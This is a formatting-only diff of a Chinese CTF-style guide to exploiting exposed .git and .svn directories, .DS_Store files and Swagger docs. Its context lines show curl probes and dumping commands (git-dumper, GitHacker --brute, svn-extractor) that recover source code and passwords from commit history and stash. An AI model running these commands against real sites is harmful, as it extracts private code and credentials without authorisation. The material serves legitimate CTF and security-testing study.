@@ -43,6 +43,7 @@ curl -s -o /dev/null -w "%{http_code}" http://target/.git/HEAD
 ```
 
 同时检查 `.git/config`，它经常暴露内部仓库地址：
+
 ```bash
 curl -s http://target/.git/config
 # [remote "origin"] url = https://git.company.com/internal/project.git
@@ -51,6 +52,7 @@ curl -s http://target/.git/config
 ### Step 2: 整体 Dump
 
 **git-dumper（快速恢复源码）：**
+
 ```bash
 pip3 install git-dumper 2>/dev/null
 git-dumper http://target/.git/ /tmp/git-dump/
@@ -60,6 +62,7 @@ cd /tmp/git-dump/
 git-dumper 会自动遍历 refs、objects、packs，重建完整的 `.git` 目录。完成后 `/tmp/git-dump/` 就是一个合法的 git 仓库。
 
 **GitHacker（推荐，恢复更完整——含 stash/所有分支/标签）：**
+
 ```bash
 pip install GitHacker 2>/dev/null
 githacker --brute --url http://target/.git/ --output-folder result
@@ -68,6 +71,7 @@ githacker --brute --url http://target/.git/ --output-folder result
 GitHacker 的 `--brute` 模式会暴力枚举分支和标签名，即使目标关闭了目录列表也能恢复。stash 里经常藏着开发者暂存的敏感修改。
 
 **GitHack（备选）：**
+
 ```bash
 python3 GitHack.py http://target/.git/
 ```
@@ -172,7 +176,7 @@ curl -s http://target/.git/objects/a1/b2c3d4e5... -o obj.bin
 ### .git 利用中常见的 CTF 模式
 
 | 模式 | 说明 |
-|------|------|
+| ------ | ------ |
 | flag 在旧提交里 | `git log -p` 发现某次提交删除了 flag |
 | 密码在 .env 历史里 | 当前 .env 是空的，但 `git show HEAD~3:.env` 有密码 |
 | stash 里有后门 | `git stash show -p` 看到调试密码 |
@@ -200,12 +204,14 @@ curl -s -o /dev/null -w "%{http_code}" http://target/.svn/wc.db
 ### Step 2: 使用工具 Dump
 
 **svn-extractor（推荐）：**
+
 ```bash
 pip3 install svn-extractor 2>/dev/null
 svn-extractor --url http://target/.svn/ --match "\.php$|\.py$|\.js$|\.env|config|flag"
 ```
 
 **dvcs-ripper（备选）：**
+
 ```bash
 perl rip-svn.pl -v -u http://target/.svn/
 ```
@@ -213,6 +219,7 @@ perl rip-svn.pl -v -u http://target/.svn/
 ### Step 3: 手动恢复（工具不可用时）
 
 **SVN 1.6（entries 文件是纯文本）：**
+
 ```bash
 # 下载 entries 文件
 curl -s http://target/.svn/entries
@@ -231,6 +238,7 @@ curl -s http://target/.svn/text-base/.env.svn-base
 ```
 
 **SVN 1.7+（wc.db 是 SQLite 数据库）：**
+
 ```bash
 # 下载 wc.db
 curl -s http://target/.svn/wc.db -o /tmp/wc.db
@@ -277,11 +285,13 @@ with DSStore.open('/tmp/DS_Store') as ds:
 ## Swagger/OpenAPI 利用
 
 发现 API 文档后重点关注：
+
 - **隐藏端点**：文档中有但页面没展示的 API（如 `/api/admin/flag`）
 - **参数定义**：知道确切参数名和类型，可精准构造请求
 - **认证方式**：Bearer token/API key/Basic auth
 
 ### API 文档泄露路径
+
 ```
 /docs (FastAPI)
 /swagger (Swagger UI)
